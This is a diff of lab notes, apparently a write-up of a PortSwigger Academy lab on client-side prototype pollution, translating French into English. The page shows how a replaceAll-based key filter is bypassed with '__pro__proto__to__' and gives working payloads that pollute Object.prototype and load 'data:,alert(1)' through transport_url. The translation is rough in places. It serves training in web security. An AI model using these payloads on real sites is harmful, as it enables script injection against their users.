@@ -1,24 +1,43 @@
 ---
+description: >-
+  Client-Side Prototype Pollution via Flawed Sanitization notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code-branch
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Client-Side Prototype Pollution via Flawed Sanitization
 
-# Prototype pollution côté client via sanitisation défectueuse
-
-### Client-side prototype pollution via flawed sanitization
+### Client-side Prototype Pollution via Flawed Sanitization
 
 {% embed url="https://portswigger.net/web-security/prototype-pollution/client-side/lab-prototype-pollution-client-side-prototype-pollution-via-flawed-sanitization" %}
 
-#### 1) Contexte et idée générale
+#### (1) Background and General Idea
 
-L’application lit les paramètres d’URL puis les transforme en objet JavaScript via `deparam(...)` :
+The application reads the URL settings and then turns them into JavaScript object via `deparam(...)`:
 
-* Elle construit `config = { params: deparam(...) }`
-* Ensuite, elle utilise `config.transport_url` pour charger un `<script src="...">`
+* It builds `config = { params: deparam(...) }`
+* Then it uses `config.transport_url` to load a `<script src="...">`
 
-Pour éviter la prototype pollution, les devs ont ajouté `sanitizeKey()` qui supprime les sous-chaînes suivantes dans les clés :\
+To avoid the pollution prototype, the devs added `sanitizeKey()` which removes the following substrings in the keys:\
 `constructor`, `__proto__`, `prototype`.
 
-Problème : cette “sanitisation” fait juste un **replaceAll**. Si on **découpe** le mot interdit en morceaux, après remplacement il peut **se reconstituer**.
+Problem: this sanitization is just a **replaceAll**. If **cut** the prohibited word into pieces, after replacement it can **reconstruct**.
 
 ```javascript
 async function logQuery(url, params) {
@@ -52,36 +71,36 @@ function sanitizeKey(key) {
 window.addEventListener("load", searchLogger);
 ```
 
-#### 2) Source : contourner le filtre et polluer `Object.prototype`
+#### 2) Source: Bypass Filter and Pollute `Object.prototype`
 
-Le filtre enlève `__proto__` si c’est présent tel quel.\
-On le reconstruit en mettant `__proto__` **au milieu** d’une clé plus grande, de manière à ce que, après suppression, la clé finale devienne exactement `__proto__`.
+The filter removes `__proto__` If it is present as it is. \
+It is rebuilt by putting `__proto__` **in the middle** of a larger key, so that, after deletion, the final key becomes exactly `__proto__`.
 
-Payload (contournement) :
+Payload:
 
 ```javascript
 ?__pro__proto__to__[foo]=bar
 ```
 
-Après sanitisation :
+After sanitization:
 
-* `__pro__proto__to__` → (suppression de `__proto__`) → `__proto__`
+* `__pro__proto__to__` → (deletion of `__proto__`) → `__proto__`
 
-Donc ça revient à faire :
+So it's like:
 
 * `?__proto__[foo]=bar` → pollution du prototype global
 
-Vérification dans la console :
+Check in console:
 
 ```javascript
-console.log({}.foo) 
+console.log({}.foo)
 ```
 
 <figure><img src="../../.gitbook/assets/image (120).png" alt="" width="520"><figcaption></figcaption></figure>
 
-#### 4) Exploit final : déclencher `alert()`
+#### (4) Final Exploit: Trigger `alert()`
 
-On pollue `transport_url` avec un schéma `data:` qui exécute du JS quand le script est chargé :
+`transport_url` is polluted with a `data:` schema that runs JS when the script is loaded:
 
 ```javascript
 ?__pro__proto__to__[transport_url]=data:,alert(1)
